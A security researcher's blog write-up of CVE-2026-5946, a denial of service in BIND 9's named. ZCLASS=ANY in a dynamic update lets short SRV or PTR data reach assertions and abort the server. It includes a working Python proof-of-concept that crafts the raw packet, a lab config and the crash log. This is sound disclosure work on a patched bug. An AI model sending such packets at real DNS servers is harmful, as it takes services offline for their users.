@@ -1,0 +1,571 @@
+---
+layout: post
+title:  "CVE-2026-5946: DoS in BIND 9's named server"
+date:   2026-10-30 00:00:00 +0000
+categories: research
+description: "How I discovered CVE-2026-5946, a family of remote, unauthenticated DoS vulnerabilities in BIND 9's named server."
+---
+
+## Prologue
+
+`named` is the DNS server component of the [BIND 9](https://www.isc.org/bind/) ecosystem. It handles DNS queries and responses and is widely used across the internet. Its codebase is written in C, and it's rather interesting because it has a lot of assertions sprinkled throughout the code. These assertions are meant to act as a sort of fallback when an unexpected state is reached. Instead of triggering undefined behavior or memory corruption, the program will terminate with an assertion failure. I guess the philosophy is that it's better to crash than to continue with memory corruption, which can lead to security issues or even RCE (spooky 😱).
+
+Therefore, I immediately thought that if I found a bug, it'd probably be a DoS via an assertion failure or program abort. To find a memory corruption bug, you'd have to find some invariant that they forgot to assert (I hope they were careful with their assertions).
+
+The commit I'm looking at is `92d3c7d011e0218faed7e74735a116a758301aa3`.
+
+## The bug
+
+As you may know, DNS queries have a **record type** and a **record class**. Some common record types are `A` (IPv4 address), `AAAA` (IPv6 address), `MX` (mail exchange), and `CNAME` (canonical name). The record class is usually `IN` for Internet, but there are other classes like `CH` for Chaosnet and `HS` for Hesiod. For BIND 9's bug bounty program, they were only interested in the `IN` class. There are a lot of record types, some of which I'd never heard of.
+
+So where does `named` handle client requests? Inside `lib/ns/client.c`, there is the `ns_client_request` function. This function builds the `ns_client_t *client` object and fills the struct fields by parsing the DNS message from the wire. `ns_client_request` ends with a call to `ns_client_request_continue`. Here, the `client` object is fully built, and further processing is dispatched through a big switch statement based on the `client->message->opcode` field. This field indicates the type of DNS operation.
+
+```c
+static void
+ns_client_request_continue(void *arg) {
+	ns_client_t *client = arg;
+
+	/* [more variable declaration and init stuff snipped] */
+
+	/* [TSIG stuff snipped] */
+
+	/* [ACL stuff snipped] */
+
+	/*
+	 * Dispatch the request.
+	 */
+	switch (client->message->opcode) {
+	case dns_opcode_query:
+		/* [snipped] */
+
+		ns_query_start(client, client->inner.handle);
+		break;
+	case dns_opcode_update:
+        /* [snipped] */
+		ns_update_start(client, client->inner.handle,
+				client->inner.sigresult);
+		break;
+	case dns_opcode_notify:
+		/* [snipped] */
+		ns_notify_start(client, client->inner.handle);
+		break;
+	case dns_opcode_iquery:
+		/* [snipped] */
+		ns_client_error(client, DNS_R_NOTIMP);
+		break;
+	default:
+		CTRACE("unknown opcode");
+		ns_client_error(client, DNS_R_NOTIMP);
+	}
+
+cleanup:
+	ns_client_async_reset(client);
+}
+```
+
+As you can see, four opcodes are handled: `query`, `update`, `notify`, and `iquery`. The last one is not implemented and will return an error. The other three call their respective functions to handle the request.
+
+After going down a few rabbit holes (an "I did some mining off camera" moment), I decided to look at the `update` opcode.
+
+DNS updates are a way to dynamically update DNS records without having to edit the zone files manually. Pretty cool, but there's a deep discussion here about permissions and security.
+
+For updates, the `ns_update_start` function dispatches to `send_update(client, zone)` for primary zones (zones that the server is authoritative for).
+
+`send_update` does the actual work of processing the update request:
+
+```c
+if (ssutable != NULL) {
+    isc_netaddr_t netaddr;
+    dns_name_t *target = NULL;
+    dst_key_t *tsigkey = NULL;
+    dns_rdata_ptr_t ptr;
+    dns_rdata_in_srv_t srv;
+
+    /* [snipped] */
+
+    if ((update_class == dns_rdataclass_in ||
+            update_class == dns_rdataclass_none) &&
+        rdata.type == dns_rdatatype_srv)
+    {
+        result = dns_rdata_tostruct(&rdata, &srv, NULL);
+        RUNTIME_CHECK(result == ISC_R_SUCCESS);
+        target = &srv.target;
+    }
+    /* [snipped] */
+}
+```
+
+It checks whether the zone has an `ssutable` (a table of authorization rules for updates). If it does, it needs to extract the `target` field of an `SRV` record because a rule may match this field. To parse the `SRV` record and extract the `target` field, it calls `dns_rdata_tostruct`.
+
+Going deeper, `dns_rdata_tostruct` uses a massive switch statement to dispatch to the correct function based on `rdata.type`.
+
+```c
+isc_result_t
+dns_rdata_tostruct(const dns_rdata_t *rdata, void *target, isc_mem_t *mctx) {
+	/* [snipped] */
+	TOSTRUCTSWITCH // auto generated switch statement
+	/* [snipped] */
+	return result;
+}
+```
+
+For the `SRV` record type, it resolves to `tostruct_in_srv`:
+
+```c
+static isc_result_t
+tostruct_in_srv(ARGS_TOSTRUCT) {
+	isc_region_t region;
+	dns_rdata_in_srv_t *srv = target;
+	dns_name_t name;
+
+	REQUIRE(rdata->rdclass == dns_rdataclass_in);
+	REQUIRE(rdata->type == dns_rdatatype_srv);
+	REQUIRE(srv != NULL);
+	REQUIRE(rdata->length != 0);
+
+	DNS_RDATACOMMON_INIT(srv, rdata->type, rdata->rdclass);
+
+	dns_name_init(&name);
+	dns_rdata_toregion(rdata, &region);
+	srv->priority = uint16_fromregion(&region);
+	isc_region_consume(&region, 2);
+	srv->weight = uint16_fromregion(&region);
+	isc_region_consume(&region, 2);
+	srv->port = uint16_fromregion(&region);
+	isc_region_consume(&region, 2);
+	dns_name_fromregion(&name, &region);
+	dns_name_init(&srv->target);
+	name_duporclone(&name, mctx, &srv->target);
+	srv->mctx = mctx;
+	return ISC_R_SUCCESS;
+}
+```
+
+Pretty straightforward: it just parses `rdata` by consuming an `isc_region_t` and filling the struct fields.
+
+Can you spot the issue? Spoiler: you can't; we need to go one level deeper!
+
+```c
+static uint16_t
+uint16_fromregion(isc_region_t *region) {
+	REQUIRE(region->length >= 2);
+
+	return (region->base[0] << 8) | region->base[1];
+}
+```
+
+This function reads the first two bytes of a region and converts them to a `uint16_t`. But there is an assertion here! `REQUIRE(region->length >= 2);` requires that the region (and thus the remaining `rdata`) contain at least two bytes.
+
+So, to trigger an assertion failure, we need to send a DNS update request with class `IN` or `NONE`, type `SRV`, and an `rdata` length of less than two bytes. We need to investigate whether it's even possible for such a record to reach the assertion without getting a `FORMERR` first.
+
+## The bug, but deeper
+
+Let's trace the code path DNS messages take from the wire through message parsing. First, recall how a DNS message is structured: it has a header, question section, answer section, authority section, and additional section. In an update request, the question section serves as the zone section and contains the zone name, record type, and record class, while the authority section serves as the update section and contains the records to be updated.
+
+`dns_message_parse` is responsible for parsing binary data from the wire into a `dns_message_t` struct. It calls `getquestions` for the question section and `getsection` for the others. To parse the update section, it calls `result = getsection(source, msg, dctx, DNS_SECTION_AUTHORITY, options);`.
+
+The interesting part of `getsection` is where it handles update records:
+
+```c
+static isc_result_t
+getsection(isc_buffer_t *source, dns_message_t *msg, dns_decompress_t dctx,
+	   dns_section_t sectionid, unsigned int options) {
+	/* [snipped] */
+
+	for (count = 0; count < msg->counts[sectionid]; count++) {
+		/* [snipped] */
+
+		/*
+		 * Read the rdata from the wire format.  Interpret the
+		 * rdata according to its actual class, even if it had a
+		 * DynDNS meta-class in the packet (unless this is a TSIG).
+		 * Then put the meta-class back into the finished rdata.
+		 */
+		rdata = newrdata(msg);
+
+		if (msg->opcode == dns_opcode_update &&
+		    update(sectionid, rdclass))
+		{
+			if (rdatalen != 0) {
+				CLEANUP(DNS_R_FORMERR);
+			}
+			/*
+			 * When the rdata is empty, the data pointer is
+			 * never dereferenced, but it must still be non-NULL.
+			 * Casting 1 rather than "" avoids warnings about
+			 * discarding the const attribute of a string,
+			 * for compilers that would warn about such things.
+			 */
+			rdata->data = (unsigned char *)1;
+			rdata->length = 0;
+			rdata->rdclass = rdclass;
+			rdata->type = rdtype;
+			rdata->flags = DNS_RDATA_UPDATE;
+			result = ISC_R_SUCCESS;
+		} else if (rdclass == dns_rdataclass_none &&
+			   msg->opcode == dns_opcode_update &&
+			   sectionid == DNS_SECTION_UPDATE)
+		{
+			result = getrdata(source, msg, dctx, msg->rdclass,
+					  rdtype, rdatalen, rdata);
+		} else {
+			result = getrdata(source, msg, dctx, rdclass, rdtype,
+					  rdatalen, rdata);
+		}
+		/* [snipped] */
+	}
+	/* [snipped] */
+	return result;
+}
+```
+
+The first branch of the `if` statement is not relevant here. `update(sectionid, rdclass)` checks whether the update class is `ANY`, but recall `if ((update_class == dns_rdataclass_in || update_class == dns_rdataclass_none) && rdata.type == dns_rdatatype_srv)` from `send_update`. We want our update class to be `IN` (add a record) or `NONE` (delete a record). As you can see, the other two branches call `getrdata`, which calls `dns_rdata_fromwire` to dispatch to the appropriate parser for the record type. `dns_rdata_fromwire` then uses a massive auto-generated switch statement:
+
+```c
+case 33: switch (rdclass) { \
+		case 1: result = fromwire_in_srv(rdclass, type, source, dctx, target); break; \
+		default: use_default = true; break; \
+		} \
+		break; \
+```
+
+For the `NONE` branch, this `rdclass` refers to `ZCLASS`, the class specified in the zone section. If it's `IN` (1), it will call `fromwire_in_srv`:
+
+```c
+static isc_result_t
+fromwire_in_srv(ARGS_FROMWIRE) {
+	dns_name_t name;
+	isc_region_t sr;
+
+	REQUIRE(type == dns_rdatatype_srv);
+	REQUIRE(rdclass == dns_rdataclass_in);
+
+	UNUSED(type);
+	UNUSED(rdclass);
+
+	dctx = dns_decompress_setpermitted(dctx, false);
+
+	dns_name_init(&name);
+
+	/*
+	 * Priority, weight, port.
+	 */
+	isc_buffer_activeregion(source, &sr);
+
+	if (sr.length < 6) {
+		return ISC_R_UNEXPECTEDEND;
+	}
+	RETERR(mem_tobuffer(target, sr.base, 6));
+	isc_buffer_forward(source, 6);
+
+	/*
+	 * Target.
+	 */
+	return dns_name_fromwire(&name, source, dctx, target);
+}
+```
+
+Sadly, `fromwire_in_srv` checks that `sr.length` is at least six bytes. If the check fails, it returns `ISC_R_UNEXPECTEDEND`, which eventually leads to a `FORMERR` response. So our exploit won't work this way. But what about the `default` branch in the switch statement? It completely skips `fromwire_in_srv`!
+
+This way, the message passes parsing and reaches `send_update`. The interesting part is that `send_update` takes `ns_client_t *client, dns_zone_t *zone` as arguments and then fetches the zone database's class using `zoneclass = dns_db_class(db);`. `zoneclass` is later used when it retrieves each resource record from the update section:
+
+```c
+MSG_SECTION_FOREACH(request, DNS_SECTION_UPDATE, name) {
+		dns_rdata_t rdata = DNS_RDATA_INIT;
+		dns_ttl_t ttl;
+		dns_rdataclass_t update_class;
+
+		INSIST(ssutable == NULL || update < maxbytypelen);
+		get_current_rr(zoneclass, name, &rdata, &covers, &ttl,
+			       &update_class);
+/* [snipped] */
+}
+```
+
+`get_current_rr` sets `rdata->rdclass` to `zoneclass`. So even if we send `ZCLASS=ANY` in the zone section (to skip `fromwire_in_srv`), `rdata->rdclass` will still be set to `IN`.
+
+```c
+static void
+get_current_rr(dns_rdataclass_t zoneclass, dns_name_t *name, dns_rdata_t *rdata,
+	       dns_rdatatype_t *covers, dns_ttl_t *ttl,
+	       dns_rdataclass_t *update_class) {
+	dns_rdataset_t *rdataset;
+	isc_result_t result;
+	rdataset = ISC_LIST_HEAD(name->list);
+	INSIST(rdataset != NULL);
+	INSIST(ISC_LIST_NEXT(rdataset, link) == NULL);
+	*covers = rdataset->covers;
+	*ttl = rdataset->ttl;
+	result = dns_rdataset_first(rdataset);
+	INSIST(result == ISC_R_SUCCESS);
+	dns_rdataset_current(rdataset, rdata);
+	INSIST(dns_rdataset_next(rdataset) == ISC_R_NOMORE);
+	*update_class = rdata->rdclass;
+	rdata->rdclass = zoneclass; // HERE
+}
+```
+
+So the plan is to send a DNS update request with `ZCLASS=ANY` and an update section requesting the deletion of an `SRV` record (`RCLASS=NONE`), with the `RDATA` length set to one byte.
+
+## The exploit
+
+`send_update` follows the code path containing the assertion only if `ssutable != NULL`, so we need to use a config file with a zone that has an `update-policy` set. The attacker doesn't even need to be authorized to send updates; there just needs to be an `ssutable` present. For this PoC, updates are authorized by a TSIG key that the attacker doesn't have.
+
+_named.conf_:
+
+```conf
+options {
+    directory "<YOUR PWD>";
+    listen-on port 5353 { 127.0.0.1; };
+};
+
+key "client-key" {
+    algorithm hmac-sha256;
+    secret "m04AX4m2GDprCrj9NDQpQQCQU2jHOsOnh4PGXrbkg4Y=";
+};
+
+zone "example.com" {
+    type primary;
+    file "db.zone";
+
+    update-policy {
+        grant client-key zonesub any; 
+    };
+};
+```
+
+_db.zone_:
+
+```zone
+$TTL 300
+@   IN SOA ns1.example.com. admin.example.com. (
+        2026110101
+        3600
+        1800
+        604800
+        300
+    )
+
+@       IN NS ns1.example.com.
+ns1     IN A 127.0.0.1
+```
+
+Python's `dns` library doesn't allow messing around with the packet too much, so I opted to craft a raw packet.
+
+Here is the PoC that crashes `named`:
+
+```python
+import socket
+import struct
+import secrets
+
+
+def encode_name(name):
+    result = b""
+
+    for label in name.rstrip(".").split("."):
+        label = label.encode()
+        result += bytes([len(label)]) + label
+
+    return result + b"\x00"
+
+
+def build_update(zone, name, rdata, ttl=0):
+    transaction_id = 0x1337
+
+    # DNS header
+    header = struct.pack(
+        "!HHHHHH",
+        transaction_id,
+        5 << 11,  # Opcode UPDATE
+        1,        # Zone count
+        0,        # Prerequisite count
+        1,        # Update count
+        0,        # Additional count
+    )
+
+    # Zone section
+    zone_section = (
+        encode_name(zone)
+        + struct.pack("!HH", 6, 255) # SOA, 1=IN, 255=ANY
+    )
+
+    # Update section
+    update_section = (
+        encode_name(name)
+        + struct.pack(
+            "!HHIH",
+            33,  # SRV
+            254, # NONE -> delete
+            ttl,
+            len(rdata),
+        )
+        + rdata
+    )
+
+    return header + zone_section + update_section
+
+
+def send_update(packet, host="127.0.0.1", port=5353):
+    with socket.create_connection((host, port), timeout=5) as sock:
+        sock.sendall(struct.pack("!H", len(packet)) + packet)
+
+        length_data = sock.recv(2)
+        if len(length_data) != 2:
+            print("Failed to receive response length")
+            return None
+
+        length = struct.unpack("!H", length_data)[0]
+
+        response = b""
+        while len(response) < length:
+            chunk = sock.recv(length - len(response))
+            if not chunk:
+                print("Connection closed by server")
+                break
+            response += chunk
+
+        flags = struct.unpack("!H", response[2:4])[0]
+
+        print(f"Flags: {flags:#06x}")
+        print(f"Opcode: {(flags >> 11) & 0xF}")
+        print(f"QR: {(flags >> 15) & 1}")
+        print(f"RCODE: {flags & 0xF}")
+
+        return flags & 0xF
+
+
+# Arbitrary SRV RDATA
+rdata = b"\x00" 
+
+packet = build_update(
+    zone="example.com.",
+    name="_service._tcp.example.com.",
+    rdata=rdata,
+)
+
+rcode = send_update(packet)
+print("RCODE:", rcode)
+```
+
+And the observed output is:
+
+```
+2026-11-03T01:31:39.791+02:00 ../lib/dns/rdata.c:2168: REQUIRE(region->length >= 2) failed
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(isc_backtrace_log+0x44) [0x7ffff7b95dd5]
+2026-11-03T01:31:39.791+02:00 ../build/named(+0x2d0b6) [0x5555555810b6]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(isc_assertion_failed+0x35) [0x7ffff7b9577b]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libdns-9.21.19-dev.so(+0x1a4bba) [0x7ffff7da4bba]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libdns-9.21.19-dev.so(+0x1524dd) [0x7ffff7d524dd]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libdns-9.21.19-dev.so(dns_rdata_tostruct+0x663) [0x7ffff7d9c00f]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libns-9.21.19-dev.so(+0x48a2f) [0x7ffff7ac1a2f]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libns-9.21.19-dev.so(ns_update_start+0x5a5) [0x7ffff7ac29d7]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libns-9.21.19-dev.so(+0x38a7f) [0x7ffff7ab1a7f]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libns-9.21.19-dev.so(ns_client_request+0xbea) [0x7ffff7ab0c7d]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x44ff6) [0x7ffff7b80ff6]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x451ec) [0x7ffff7b811ec]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x445e4) [0x7ffff7b805e4]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x44767) [0x7ffff7b80767]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x4482f) [0x7ffff7b8082f]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x44903) [0x7ffff7b80903]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x44bfe) [0x7ffff7b80bfe]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x4529f) [0x7ffff7b8129f]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x46347) [0x7ffff7b82347]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x376c0) [0x7ffff7b736c0]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(isc__nm_readcb+0x122) [0x7ffff7b73805]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(isc__nm_tcp_read_cb+0x21b) [0x7ffff7b87455]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libuv.so.1(+0x22cab) [0x7ffff7a66cab]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libuv.so.1(+0x23028) [0x7ffff7a67028]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libuv.so.1(+0x28bdb) [0x7ffff7a6cbdb]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libuv.so.1(uv_run+0x1b8) [0x7ffff7a53ce8]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x76463) [0x7ffff7bb2463]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x8e08d) [0x7ffff7bca08d]
+2026-11-03T01:31:39.791+02:00 /bind9/build/libisc-9.21.19-dev.so(+0x8e0e4) [0x7ffff7bca0e4]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libc.so.6(+0xa1e2e) [0x7ffff70a1e2e]
+2026-11-03T01:31:39.791+02:00 /lib/x86_64-linux-gnu/libc.so.6(+0x133a4c) [0x7ffff7133a4c]
+2026-11-03T01:31:39.791+02:00 exiting (due to assertion failure)
+[1]    659327 IOT instruction (core dumped)  ../build/named -c named.conf -g -f
+```
+
+
+## There is more!
+
+I've only talked about `SRV` records so far, but the same behavior can be triggered with a `PTR` record:
+
+Snippet from `send_update`:
+
+```c
+if ((update_class == dns_rdataclass_in ||
+			     update_class == dns_rdataclass_none) &&
+			    rdata.type == dns_rdatatype_ptr)
+{
+	result = dns_rdata_tostruct(&rdata, &ptr, NULL);
+	RUNTIME_CHECK(result == ISC_R_SUCCESS);
+	target = &ptr.ptr;
+}
+```
+
+Moving on, there are more crashes hidden here! Keep in mind the interesting behavior: setting `ZCLASS=ANY` in the zone section allows us to skip the `fromwire_in_*` functions that may have length checks. So are there any other code paths that trigger assertion failures when you send short `rdata`? Yes, there are!
+
+Near the end of `send_update`, there is a call to `update_action`, which proceeds with the update and modifies the zone database records.
+
+If `update_class` is `NONE` (delete), `update_action` does the following:
+
+```c
+static bool
+rr_equal_p(dns_rdata_t *update_rr, dns_rdata_t *db_rr) {
+    return dns_rdata_casecompare(update_rr, db_rr) == 0 ? true : false;
+}
+
+...
+
+} else if (update_class == dns_rdataclass_none) {
+    ...
+    CHECK(delete_if(rr_equal_p, db, ver, name, rdata.type,
+            covers, &rdata, &diff));
+}
+```
+
+`delete_if` iterates over records in the zone database and calls `rr_equal_p` to check whether each record matches the one we want to delete. `rr_equal_p` calls `dns_rdata_casecompare`, which uses another huge auto-generated switch statement: `CASECOMPARESWITCH`.
+
+```c
+switch (rdata1->type) { \
+	case 1: switch (rdata1->rdclass) { \
+		case 1: result = casecompare_in_a(rdata1, rdata2); break; \
+		case 3: result = casecompare_ch_a(rdata1, rdata2); break; \
+		case 4: result = casecompare_hs_a(rdata1, rdata2); break; \
+		default: use_default = true; break; \
+		} \
+		break; \
+	case 2: result = casecompare_ns(rdata1, rdata2); break; \
+	case 3: result = casecompare_md(rdata1, rdata2); break; \
+	case 4: result = casecompare_mf(rdata1, rdata2); break; \
+	case 5: result = casecompare_cname(rdata1, rdata2); break; \
+/* [snipped] */
+	}
+```
+
+And we quite literally have a **jackpot** here! Inspect any of those functions and you'll find that almost all of them require:
+
+```c
+REQUIRE(rdata1->length != 0);
+REQUIRE(rdata2->length != 0);
+```
+
+## The patch
+
+The whole exploit is based on class confusion that allows us to skip the `fromwire_in_*` functions, meaning a patch would just have to restrict dynamic updates to `ZCLASS=IN`.
+
+The patch that fixes the issue: [commit `21c8ba4f`](https://gitlab.isc.org/isc-projects/bind9/-/commit/21c8ba4f0bfe6f0b74681e0373022736d69cb596).
+
+And the issue: [ISC's issue tracker](https://gitlab.isc.org/isc-projects/bind9/-/work_items/5784#issues-covered-by-this-cve).
+
+## Conclusion
+
+That's all, folks! I liked finding and researching this bug because the exploit is so simple. It all relies on bypassing `fromwire_in_*` and on the normalization of the `rdata` class to `zoneclass`.
+
+Timeline:
+
+- 03-03-2026: Submitted multiple reports related to this family of bugs
+- 07-04-2026: Reports accepted and rewarded
+- 01-05-2026: Patch commit merged
